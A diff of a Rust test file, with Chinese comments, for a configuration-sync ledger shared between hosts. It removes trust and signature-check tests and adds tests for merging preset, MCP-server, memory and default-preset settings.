-/// 令牌找不到了、插件连数据一起删过：不算用户清掉的，照账上的补回来。原来就用着它，不用再问一遍。
+/// 令牌找不到了、插件连数据一起删过：不算用户清掉的，照账上的补回来。
 #[test]
-fn 丢了的照账上的补_不用再问() {
+fn 丢了的照账上的补() {
     let (mut pc, mut srv) = pair();
-    pc.trusts.insert("srv");
     srv.set("frg:g", Some(forge("t1")));
     settle(&mut pc, &mut srv);
-    pc.trusts.remove("srv");
     let lost = Aside {
         lost: ["frg:g".to_string()].into(),
         ..Aside::default()
@@ -1092,7 +724,6 @@ fn 丢了的照账上的补_不用再问() {
         pc.ledger.aside(Class::Forges, lost.clone());
         let before = pc.ledger.rows.clone();
         pc.record();
-        assert_eq!(pc.doubts(), [""; 0]);
         assert_eq!(pc.ledger.rows, before);
         // 补上以前又重启过
         let kept = serde_json::to_string(&pc.ledger).unwrap();
@@ -1109,41 +740,7 @@ fn 丢了的照账上的补_不用再问() {
     assert_eq!(srv.field("frg:g", "hid.token"), "");
 }
 
-/// 等着采用的写着是谁改的：签名对得上才算数。
-#[test]
-fn 等着采用的_说得出是不是它改的() {
-    let (mut pc, mut srv) = pair();
-    pc.set("pre:a", Some(preset("a", "one")));
-    pc.set("pre:b", Some(preset("b", "two")));
-    settle(&mut pc, &mut srv);
-    srv.put("pre:a", "command", json!("three"));
-    srv.set("pre:b", None);
-    settle(&mut pc, &mut srv);
-    let doubts = pc.act(|ledger, _, trusts| ledger.doubts(trusts));
-    let signed = |pc: &Host, doubt: &Doubt, names: &[&'static str]| {
-        let names = names.iter().copied().collect();
-        (pc.ledger).signed(doubt, &|claim| Host::trusted(&names, claim))
-    };
-    assert_eq!(doubts.len(), 2);
-    for doubt in &doubts {
-        assert!(signed(&pc, doubt, &["srv"]) && !signed(&pc, doubt, &["pc"]));
-    }
-    // 说是电脑改的，签名对不上
-    let mut part = srv.ledger.part(&all());
-    let row = part.rows.get_mut("pre:a").unwrap();
-    let seal = row.seals.get_mut("run").unwrap();
-    seal.at = Stamp {
-        at: pc.wall + 5,
-        by: "pc".into(),
-    };
-    pc.act(|ledger, hand, _| ledger.merge(&all(), &part, false, hand));
-    let doubts = pc.act(|ledger, _, trusts| ledger.doubts(trusts));
-    let forged = doubts.iter().find(|doubt| doubt.key == "pre:a").unwrap();
-    assert_eq!(forged.at.by, "pc");
-    assert!(!signed(&pc, forged, &["pc", "srv"]));
-}
-
-/// 几台随便改、随便碰，最后账都一样；没用上的都列在等人采用的里。
+/// 几台随便改、随便碰，最后账都一样，在用的就是账上的。
 #[test]
 fn 怎么转达都得到同一份() {
     // 固定的随机数，挂了能重来
@@ -1166,7 +763,7 @@ fn 怎么转达都得到同一份() {
     }
     fn touch(hosts: &mut [Host], a: usize, b: usize) {
         if a != b {
-            let mut other = std::mem::replace(&mut hosts[b], Host::new("空", &[]));
+            let mut other = std::mem::replace(&mut hosts[b], Host::new("空"));
             meet(&mut hosts[a], &mut other);
             hosts[b] = other;
         }
@@ -1176,11 +773,9 @@ fn 怎么转达都得到同一份() {
         "pre:a", "pre:b", "pre:c", "plg:x", "plg:y", "frg:g", "not:1", "not:2",
     ];
     for round in 0..60 {
-        // 一半的轮里都信得过，另一半只信自己
-        let trusts: &[&str] = if round % 2 == 0 { &names } else { &[] };
         let mut hosts: Vec<Host> = Vec::new();
         for me in names {
-            let mut host = Host::new(me, trusts);
+            let mut host = Host::new(me);
             host.wall = 1_000 + roll(2_000) as u64;
             for key in keys {
                 if roll(3) == 0 {
@@ -1194,18 +789,10 @@ fn 怎么转达都得到同一份() {
         for _ in 0..40 {
             let at = roll(hosts.len());
             let key = keys[roll(keys.len())];
-            match roll(8) {
+            match roll(5) {
                 0 | 1 => {
                     let value = (roll(4) != 0).then(|| write(&mut roll, key));
                     hosts[at].set(key, value);
-                }
-                2 => drop(hosts[at].answer(key, true)),
-                3 => drop(hosts[at].answer(key, false)),
-                4 if roll(3) == 0 => drop(hosts[at].ledger.leave(key)),
-                4 => {
-                    let mine = roll(2) == 0;
-                    hosts[at].act(|ledger, hand, _| ledger.join(key, mine, hand));
-                    hosts[at].follow();
                 }
                 _ => touch(&mut hosts, at, roll(names.len())),
             }
@@ -1220,17 +807,11 @@ fn 怎么转达都得到同一份() {
         for at in 0..hosts.len() {
             let me = format!("第 {round} 轮 {}", hosts[at].me);
             assert!(same(&hosts[0], &hosts[at]), "{me} 和 pc 不一样");
-            let doubts = hosts[at].doubts();
-            if round % 2 == 0 {
-                assert_eq!(doubts, [""; 0], "{me}");
-            }
             let host = &hosts[at];
             let here: BTreeSet<&String> = host.here.iter().map(|(key, _)| key).collect();
             for key in host.ledger.rows.keys().chain(here) {
-                let known = host.ledger.alone.contains(key)
-                    || doubts.iter().any(|doubt| doubt.starts_with(key.as_str()));
                 let agreed = host.ledger.rows.get(key).map(|row| &row.fields);
-                assert!(known || host.get(key) == agreed, "{me} {key}");
+                assert_eq!(host.get(key), agreed, "{me} {key}");
             }
         }
     }
@@ -1242,7 +823,7 @@ fn server(name: &str) -> Value {
 
 #[test]
 fn 断开时一台改名_一台关掉一家_两样都留下() {
-    let (mut pc, mut srv) = (Host::new("pc", &["srv"]), Host::new("srv", &["pc"]));
+    let (mut pc, mut srv) = pair();
     settle(&mut pc, &mut srv);
     pc.set("mcp:docs", Some(server("docs")));
     settle(&mut pc, &mut srv);
@@ -1257,7 +838,6 @@ fn 断开时一台改名_一台关掉一家_两样都留下() {
             assert_eq!(host.get("mcp:docs").unwrap()["name"], name);
             assert_eq!(host.get("mcp:docs").unwrap()["off"], off);
         }
-        assert!(pc.doubts().is_empty() && srv.doubts().is_empty());
     }
     // 都允许了：那一组空了，也要传到
     let mut now = srv.get("mcp:docs").unwrap().clone();
@@ -1268,24 +848,8 @@ fn 断开时一台改名_一台关掉一家_两样都留下() {
 }
 
 #[test]
-fn 服务器放宽了带给谁_要采用() {
-    let (mut pc, mut srv) = pair();
-    settle(&mut pc, &mut srv);
-    let mut one = server("docs");
-    one["off"] = json!(["codex"]);
-    pc.set("mcp:docs", Some(one));
-    settle(&mut pc, &mut srv);
-    let mut now = srv.get("mcp:docs").unwrap().clone();
-    now.remove("off");
-    srv.set("mcp:docs", Some(json!(now)));
-    settle(&mut pc, &mut srv);
-    assert_eq!(pc.field("mcp:docs", "off"), r#"["codex"]"#);
-    assert_eq!(pc.doubts(), ["mcp:docs 改 off srv"]);
-}
-
-#[test]
 fn 以前的分组记的_当作头一次记() {
-    let (mut pc, mut srv) = (Host::new("pc", &["srv"]), Host::new("srv", &["pc"]));
+    let (mut pc, mut srv) = pair();
     settle(&mut pc, &mut srv);
     pc.set("mcp:docs", Some(server("docs")));
     pc.set("mcp:old", Some(server("old")));
@@ -1305,8 +869,7 @@ fn 以前的分组记的_当作头一次记() {
     assert_eq!(srv.ledger.rows["pre:a"], preset, "别的类不动");
     pc.wall += 500;
     settle(&mut pc, &mut srv);
-    assert!(pc.doubts().is_empty() && srv.doubts().is_empty());
-    assert!(pc.ledger.alone.is_empty() && srv.ledger.alone.is_empty());
+    assert_eq!(pc.ledger.rows["mcp:docs"], srv.ledger.rows["mcp:docs"]);
     // 之后照常
     srv.put("mcp:docs", "name", json!("文档"));
     pc.set("mcp:old", None);
@@ -1317,4 +880,173 @@ fn 以前的分组记的_当作头一次记() {
     let before = pc.ledger.clone();
     pc.ledger.regroup();
     assert_eq!(pc.ledger, before);
+}
+
+/// 内置预设在各台是各自新加的一条：各台写的「原来用没用着」凑得齐，后加的也不盖掉已经选过的；先后不影响结果。
+#[test]
+fn 用在哪几台的几格_没写的不算删了() {
+    let kind = Kind::of(&key(PRESET, "pi")).unwrap();
+    let row = |at: &str, name: &str, value: Value| Row {
+        fields: Fields::from([(name.to_string(), value)]),
+        meta: Meta {
+            base: serde_json::from_value(at.into()).unwrap(),
+            ..Meta::default()
+        },
+        ..Row::default()
+    };
+    let joined = |rows: [&Row; 3]| {
+        let mut all = rows[0].clone();
+        rows[1..]
+            .iter()
+            .for_each(|row| merge_row(kind, &mut all, row));
+        all
+    };
+    let (a, b) = (
+        row("5.a", "was.a", true.into()),
+        row("7.b", "was.b", false.into()),
+    );
+    let c = row("9.c", "was.c", true.into());
+    let all = joined([&a, &b, &c]);
+    assert_eq!(
+        all.fields.keys().collect::<Vec<_>>(),
+        ["was.a", "was.b", "was.c"]
+    );
+    assert_eq!(all, joined([&c, &a, &b]));
+    let picked = row("6.a", HOSTS, json!(["a"]));
+    let all = joined([&picked, &b, &c]);
+    assert_eq!(all.fields[HOSTS], json!(["a"]));
+    assert_eq!(all, joined([&c, &b, &picked]));
+}
+
+/// 内置预设账上只有用在哪几台，看着都一样：只有一台有的（它的插件带来的）不并进别的。
+#[test]
+fn 内置预设只认编号_不因为看着一样就并掉() {
+    let was = |machine: &str, on: bool| json!({ format!("was.{machine}"): on });
+    let mut pc = Host::with("pc", 1_000, &[("pre:claude", was("pc", true))]);
+    let mut srv = Host::with(
+        "srv",
+        9_000,
+        &[
+            ("pre:claude", was("srv", true)),
+            ("pre:tool/run", was("srv", false)),
+        ],
+    );
+    settle(&mut pc, &mut srv);
+    for host in [&pc, &srv] {
+        assert_eq!(host.field("pre:claude", "was.srv"), "true");
+        assert_eq!(host.field("pre:tool/run", "was.srv"), "false");
+    }
+}
+
+/// 一台升级后删了预设，另一台之后才升级、补上自己原来用没用着：不因为补了这一格又回来。
+#[test]
+fn 删了的预设_不因为别的主机晚升级又回来() {
+    let (mut pc, mut srv) = pair();
+    pc.set("pre:custom-a", Some(preset("a", "one")));
+    settle(&mut pc, &mut srv);
+    pc.set("pre:custom-a", None);
+    pc.record();
+    srv.wall += 1_000;
+    srv.put("pre:custom-a", "was.srv", json!(true));
+    settle(&mut pc, &mut srv);
+    for host in [&pc, &srv] {
+        assert_eq!(host.get("pre:custom-a"), None);
+    }
+    // 真改过的照旧：后改的赢
+    let (mut pc, mut srv) = pair();
+    pc.set("pre:custom-a", Some(preset("a", "one")));
+    settle(&mut pc, &mut srv);
+    pc.set("pre:custom-a", None);
+    pc.record();
+    srv.wall += 1_000;
+    srv.put("pre:custom-a", "name", json!("b"));
+    settle(&mut pc, &mut srv);
+    assert_eq!(pc.field("pre:custom-a", "name"), r#""b""#);
+}
+
+/// 只改过名称的两份也都留着。
+#[test]
+fn 原来同一个编号_只有名称不同_也留两份() {
+    let mut pc = Host::with("pc", 1_000, &[("pre:custom-a", preset("甲", "one"))]);
+    let mut srv = Host::with("srv", 9_000, &[("pre:custom-a", preset("乙", "one"))]);
+    settle(&mut pc, &mut srv);
+    for host in [&pc, &srv] {
+        let mut names: Vec<_> = (host.here.iter())
+            .map(|(key, _)| host.field(key, "name"))
+            .collect();
+        names.sort();
+        assert_eq!(names, [r#""乙""#, r#""甲""#]);
+    }
+}
+
+/// 记忆的开关、名单两台各写各的，头一次对上时凑起来。
+#[test]
+fn 记忆的设置_两台原来的凑起来() {
+    let mut pc = Host::with(
+        "pc",
+        1_000,
+        &[(
+            "mst:all",
+            json!({ "on": true, "picked": true, "pick.x": true }),
+        )],
+    );
+    let mut srv = Host::with(
+        "srv",
+        9_000,
+        &[(
+            "mst:all",
+            json!({ "auto": true, "picked": true, "pick.y": true }),
+        )],
+    );
+    settle(&mut pc, &mut srv);
+    for host in [&pc, &srv] {
+        for name in ["on", "auto", "pick.x", "pick.y"] {
+            assert_eq!(host.field("mst:all", name), "true", "{name}");
+        }
+    }
+    // 之后在哪台关掉都关掉
+    srv.set(
+        "mst:all",
+        Some(json!({ "auto": true, "picked": true, "pick.y": true })),
+    );
+    settle(&mut pc, &mut srv);
+    assert_eq!(pc.field("mst:all", "on"), "");
+    assert_eq!(pc.field("mst:all", "pick.x"), "");
+}
+
+/// 默认预设和先后在一条里：另一台只有先后，没设过默认的，不当成清空了它。
+#[test]
+fn 只有一台设过默认预设_留着它_先后凑起来() {
+    let mine = json!({ "preset": "custom-a", "order": ["custom-a"] });
+    let theirs = json!({ "order": ["claude", "custom-b"] });
+    // 原来就有的、后来才写上的，谁先谁后都一样
+    for (a, b, late) in [
+        (1_000, 9_000, false),
+        (9_000, 1_000, false),
+        (1_000, 9_000, true),
+    ] {
+        let (mut pc, mut srv) = match late {
+            true => (Host::with("pc", a, &[]), Host::with("srv", b, &[])),
+            false => (
+                Host::with("pc", a, &[("def:default", mine.clone())]),
+                Host::with("srv", b, &[("def:default", theirs.clone())]),
+            ),
+        };
+        if late {
+            pc.record();
+            srv.record();
+            pc.set("def:default", Some(mine.clone()));
+            pc.record();
+            srv.set("def:default", Some(theirs.clone()));
+            srv.record();
+        }
+        settle(&mut pc, &mut srv);
+        for host in [&pc, &srv] {
+            assert_eq!(host.field("def:default", "preset"), r#""custom-a""#);
+        }
+        // 清空是明着做的，各台跟着
+        srv.set("def:default", Some(theirs.clone()));
+        settle(&mut pc, &mut srv);
+        assert_eq!(pc.field("def:default", "preset"), "");
+    }
 }
